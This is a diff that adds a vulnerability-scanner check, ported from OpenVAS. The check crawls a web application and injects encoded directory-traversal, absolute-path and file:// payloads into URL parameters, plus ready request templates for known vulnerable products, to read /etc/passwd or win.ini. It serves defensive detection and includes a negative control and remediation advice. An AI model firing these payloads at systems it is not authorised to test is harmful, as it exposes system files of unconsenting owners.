@@ -1,0 +1,391 @@
+# Generic HTTP directory traversal / file inclusion in URL parameters
+#
+# Ported from OpenVAS/Greenbone NVT 2017/gb_generic_http_web_app_params_dir_trav.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.113002, GPL-2.0-only).
+#
+# The NASL replaces the value of every spidered URL parameter with traversal
+# patterns (traversal_pattern() x prefixes x suffixes) pointing at a
+# world-readable benign file (traversal_files(): /etc/passwd, win.ini) and
+# reports a hit when the file's signature shows up in the response.
+#
+# noctis has no web spider, so this feed:
+#   1. crawls the landing page (GET /, redirects followed) and turns every
+#      same-origin link / src / form action that carries a query string into one
+#      injection target per parameter (max 8 targets);
+#   2. adds the request templates of the products the NASL lists that could be
+#      confirmed from public sources (Joomla Scriptegrator, puppeteer-renderer,
+#      spring-boot-actuator-logview, Leadsec SSL VPN, HSC Mailinspector, Pichome);
+#   3. for each target, sends the NASL's traversal / absolute / file:// payloads
+#      verbatim over tcp_connect (HTTP/1.0 — reqwest would normalise ../ and %2e).
+#
+# Better than the NASL: a signature hit is only reported when a negative control
+# — the very same request with the file name swapped for a non-existent one —
+# does NOT carry the signature. A page that always shows passwd-like text (docs,
+# tutorials, reflected input) is therefore not reported, and a noisy target is
+# dropped so the remaining targets are still tried.
+#
+# Benign proof: the file read is /etc/passwd or win.ini, never written or deleted.
+uid: 11034a70-4114-46ad-8bda-11d5e1c1963a
+name: "Generic HTTP Directory Traversal / File Inclusion (Web Application URL Parameter)"
+description: |
+  Injects directory traversal, absolute-path and file:// payloads into the URL
+  parameters of the web application (parameters discovered on the landing page,
+  plus known vulnerable endpoints of the affected products) and confirms an
+  arbitrary file read by retrieving /etc/passwd or win.ini. A negative control
+  request for a non-existent file must not carry the file signature.
+cves:
+  - CVE-2005-3947
+  - CVE-2009-3151
+  - CVE-2010-0759
+  - CVE-2010-0760
+  - CVE-2011-10009
+  - CVE-2014-125125
+  - CVE-2018-14957
+  - CVE-2018-25113
+  - CVE-2019-7254
+  - CVE-2020-13886
+  - CVE-2021-21234
+  - CVE-2021-41291
+  - CVE-2022-26271
+  - CVE-2023-22047
+  - CVE-2023-38879
+  - CVE-2023-49031
+  - CVE-2024-10100
+  - CVE-2024-21136
+  - CVE-2024-26291
+  - CVE-2024-26293
+  - CVE-2024-27292
+  - CVE-2024-3234
+  - CVE-2024-34470
+  - CVE-2024-36527
+  - CVE-2024-40422
+  - CVE-2024-45241
+  - CVE-2024-5334
+  - CVE-2024-55457
+  - CVE-2024-56198
+  - CVE-2024-5926
+  - CVE-2024-6911
+  - CVE-2024-7928
+  - CVE-2025-10708
+  - CVE-2025-10709
+  - CVE-2025-1743
+  - CVE-2025-24963
+  - CVE-2025-27956
+  - CVE-2025-28367
+  - CVE-2025-3021
+  - CVE-2025-31131
+  - CVE-2025-34031
+  - CVE-2025-34047
+  - CVE-2025-34048
+  - CVE-2025-44137
+  - CVE-2025-46002
+  - CVE-2025-47423
+  - CVE-2025-50971
+  - CVE-2025-55526
+  - CVE-2025-7488
+  - CVE-2025-7625
+cvss: 7.5
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [http, generic, path-traversal, lfi, file-read, web-application]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2005-3947"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2010-0759"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2010-0760"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2021-21234"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2024-36527"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2025-34047"
+  - "OpenVAS NVT 2017/gb_generic_http_web_app_params_dir_trav.nasl (GPL-2.0-only)"
+
+vars:
+  # Request templates. {P} is replaced by each payload; a template without {P}
+  # is a complete request, sent once.
+  known_targets:
+    - "/plugins/system/cdscriptegrator/libraries/highslide/js/jsloader.php?files[]={P}"  # CVE-2010-0759
+    - "/plugins/system/cdscriptegrator/libraries/jquery/js/jsloader.php?files[]={P}"     # CVE-2010-0760
+    - "/plugins/system/cdscriptegrator/libraries/jquery/js/ui/jsloader.php?file={P}"     # CVE-2010-0760
+    - "/html?url={P}"                                                                   # CVE-2024-36527
+    - "/manage/log/view?filename=etc/passwd&base=../../../../../../../../../../"         # CVE-2021-21234
+    - "/log/view?filename=etc/passwd&base=../../../../../../../../../../"                # CVE-2021-21234
+    - "/vpn/user/download/client?ostype={P}"                                            # CVE-2025-34047
+    - "/mailinspector/public/loader.php?path={P}"                                       # CVE-2024-34470
+    - "/index.php?mod=textviewer&src={P}"                                               # CVE-2025-1743
+
+steps:
+  # ── State — every var a script writes back must exist beforehand ─────────
+  - id: init-payloads
+    action: set_var
+    var_name: payloads
+    var_value: []
+  - id: init-targets
+    action: set_var
+    var_name: targets
+    var_value: []
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: false
+  - id: init-hit-path
+    action: set_var
+    var_name: hit_path
+    var_value: ""
+  - id: init-hit-line
+    action: set_var
+    var_name: hit_line
+    var_value: ""
+  - id: init-hit-neg
+    action: set_var
+    var_name: hit_neg
+    var_value: ""
+  - id: init-noisy
+    action: set_var
+    var_name: noisy
+    var_value: []
+  - id: init-root
+    action: set_var
+    var_name: root
+    var_value: {status: 0, body: "", url: ""}
+
+  # ── Payloads: traversal_pattern() encodings x traversal_files(), plus the
+  #    NASL's absolute-path / file:// / prefix / suffix variants (depth 10) ──
+  - id: build-payloads
+    action: script
+    code: |
+      let d = 10;
+      let unix = ["../", "..%2f", "%2e%2e%2f", "%2e%2e/", "....//", "%252e%252e%252f", "%c0%ae%c0%ae/"];
+      let win = ["..%5c", "%2e%2e%5c"];
+      let p = [];
+      for t in unix { p.push(crap(d * t.len(), t) + "etc/passwd"); }
+      for t in unix { p.push(crap(d * t.len(), t) + "windows/win.ini"); }
+      for t in win { p.push(crap(d * t.len(), t) + "windows%5cwin.ini"); }
+      let up = crap(30, "../");
+      p.push("/etc/passwd");
+      p.push("file:///etc/passwd");
+      p.push("file:///c:/windows/win.ini");
+      p.push("c:%5cwindows%5cwin.ini");
+      p.push(up + "etc/passwd%00");
+      p.push(up + "etc/passwd%00index.htm");
+      p.push(up + "etc/passwd%23vt/test");
+      p.push("%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F" + up + "etc/passwd");
+      p.push("//////" + up + "etc/passwd");
+      p.push("/%5c" + up + "etc/passwd");
+      payloads = p;
+      p.len()
+    store_as: payload_count
+
+  # ── Crawl the landing page for parameterised same-origin URLs ────────────
+  - id: landing
+    action: http_request
+    method: GET
+    path: "/"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: true
+    timeout_secs: 10
+    store_as: root
+
+  - id: crawl
+    action: script
+    code: |
+      let body = if type_of(root.body) == "string" { root.body } else { "" };
+      // Directory of the (possibly redirected) landing URL, for relative links.
+      let base = "/";
+      if type_of(root.url) == "string" {
+        let u = root.url;
+        let s = u.index_of("://");
+        if s >= 0 {
+          let rest = u.sub_string(s + 3);
+          let slash = rest.index_of("/");
+          if slash >= 0 {
+            let path = rest.sub_string(slash);
+            let q = path.index_of("?");
+            if q >= 0 { path = path.sub_string(0, q); }
+            let last = 0;
+            let k = path.index_of("/");
+            while k >= 0 { last = k; k = path.index_of("/", k + 1); }
+            base = path.sub_string(0, last + 1);
+          }
+        }
+      }
+      let found = [];
+      let seen = [];
+      for attr in ["href=", "src=", "action=", "HREF=", "SRC=", "ACTION="] {
+        let parts = split(body, attr);
+        let n = 0;
+        for k in 1..parts.len() {
+          n += 1;
+          if n > 300 || found.len() >= 8 { break; }
+          let s = parts[k];
+          if s.len() < 3 { continue; }
+          let qc = s.sub_string(0, 1);
+          if qc != "\"" && qc != "'" { continue; }
+          let e = s.index_of(qc, 1);
+          if e < 2 { continue; }
+          let url = s.sub_string(1, e - 1);
+          url.replace("&amp;", "&");
+          let h = url.index_of("#");
+          if h >= 0 { url = url.sub_string(0, h); }
+          let lower = url.to_lower();
+          if lower.starts_with("javascript:") || lower.starts_with("mailto:") { continue; }
+          // Absolute / protocol-relative URL: keep it only when it points at the target.
+          if lower.starts_with("http://") || lower.starts_with("https://") || url.starts_with("//") {
+            let rest = url.sub_string(url.index_of("//") + 2);
+            let slash = rest.index_of("/");
+            let auth = if slash >= 0 { rest.sub_string(0, slash) } else { rest };
+            let colon = auth.index_of(":");
+            let hostpart = if colon >= 0 { auth.sub_string(0, colon) } else { auth };
+            if hostpart.to_lower() != target_host.to_lower() { continue; }
+            url = if slash >= 0 { rest.sub_string(slash) } else { "/" };
+          } else if !url.starts_with("/") {
+            if url.starts_with("?") { url = "/" + url; } else { url = base + url; }
+          }
+          let qi = url.index_of("?");
+          if qi < 0 { continue; }
+          let path = url.sub_string(0, qi);
+          if path == "" { path = "/"; }
+          path.replace(" ", "%20");
+          let params = split(url.sub_string(qi + 1), "&");
+          for j in 0..params.len() {
+            let eq = params[j].index_of("=");
+            if eq < 1 { continue; }
+            let name = params[j].sub_string(0, eq);
+            let key = path + "|" + name;
+            if seen.contains(key) { continue; }
+            seen.push(key);
+            let rebuilt = [];
+            for m in 0..params.len() {
+              let pm = params[m];
+              pm.replace(" ", "%20");
+              if m == j { rebuilt.push(name + "={P}"); } else { rebuilt.push(pm); }
+            }
+            let t = path + "?";
+            for m in 0..rebuilt.len() {
+              if m > 0 { t += "&"; }
+              t += rebuilt[m];
+            }
+            found.push(t);
+            if found.len() >= 8 { break; }
+          }
+        }
+      }
+      // Discovered parameters first, then the known vulnerable endpoints.
+      targets = found + known_targets;
+      found.len()
+    store_as: crawled_count
+
+  # ── Inject every payload into every target ───────────────────────────────
+  # 17 targets max (8 crawled + 9 known) x 26 payloads. Iteration i probes
+  # target i / 26 with payload i % 26; a template without {P} only on payload 0.
+  - id: reset
+    action: set_var
+    var_name: resp
+    var_value: {connected: false, banner: ""}
+    loop:
+      count: 442
+      var: i
+
+  - id: pick
+    action: script
+    code: |
+      let np = payloads.len();
+      let ti = i / np;
+      let pi = i % np;
+      let c = #{send: false, path: "", neg: ""};
+      if !hit && ti < targets.len() && !noisy.contains(ti) {
+        let t = targets[ti];
+        let path = "";
+        if t.contains("{P}") {
+          path = t;
+          path.replace("{P}", payloads[pi]);
+        } else if pi == 0 {
+          path = t;
+        }
+        if path != "" {
+          // Negative control: the same request for a file that does not exist.
+          let neg = path;
+          neg.replace("passwd", "noctis-nx-passwd");
+          neg.replace("win.ini", "noctis-nx.ini");
+          c = #{send: true, path: path, neg: neg, ti: ti};
+        }
+      }
+      c
+    store_as: cur
+
+  - id: probe
+    action: tcp_connect
+    condition: "cur.send"
+    port: "{{port}}"
+    timeout_secs: 8
+    send: "GET {{cur.path}} HTTP/1.0\r\nHost: {{target_host}}\r\nUser-Agent: Mozilla/5.0\r\nAccept: */*\r\nConnection: close\r\n\r\n"
+    store_as: resp
+
+  - id: judge
+    action: script
+    code: |
+      let sig = "root:[^:\r\n]*:0:[01]:[^\r\n]*|\\[(fonts|extensions)\\]";
+      let b = if type_of(resp.banner) == "string" { resp.banner } else { "" };
+      let m = if cur.send { eregmatch(sig, b) } else { () };
+      if type_of(m) == "array" && m.len() > 0 {
+        #{cand: true, line: m[0]}
+      } else {
+        #{cand: false, line: ""}
+      }
+    store_as: verdict
+
+  - id: control
+    action: tcp_connect
+    condition: "verdict.cand"
+    port: "{{port}}"
+    timeout_secs: 8
+    send: "GET {{cur.neg}} HTTP/1.0\r\nHost: {{target_host}}\r\nUser-Agent: Mozilla/5.0\r\nAccept: */*\r\nConnection: close\r\n\r\n"
+    store_as: ctrl
+
+  - id: confirm
+    action: script
+    code: |
+      if verdict.cand {
+        let sig = "root:[^:\r\n]*:0:[01]:|\\[(fonts|extensions)\\]";
+        let cb = if type_of(ctrl.banner) == "string" { ctrl.banner } else { "" };
+        if ctrl.connected && !ereg(sig, cb) {
+          hit = true;
+          hit_path = cur.path;
+          hit_neg = cur.neg;
+          hit_line = verdict.line;
+        } else {
+          // The signature is there whatever file is asked for: not a file read.
+          noisy.push(cur.ti);
+        }
+      }
+      hit
+
+  # ── Report ───────────────────────────────────────────────────────────────
+  # The one-shot `loop:` keeps this step out of the injection loop's group
+  # (the runner runs every following non-loop step once per iteration).
+  - id: report
+    action: match
+    condition: "hit"
+    loop:
+      count: 1
+      var: report_pass
+    source: hit_line
+    pattern: "."
+    on_match:
+      finding:
+        title: "Directory traversal / file inclusion in a URL parameter"
+        description: |
+          The web application returned the content of a file outside its web
+          root when a URL parameter was set to a directory traversal, absolute
+          path or file:// payload. The same request for a non-existent file
+          did not return the file signature, which rules out a page that
+          always shows such text.
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "GET {{hit_path}} → {{hit_line}} | control GET {{hit_neg}} → signature absent"
+        remediation: |
+          Update the affected product. Validate file and path parameters against
+          an allow-list of names, reject ../, encoded separators, absolute paths
+          and URL schemes, and resolve paths under a fixed base directory.
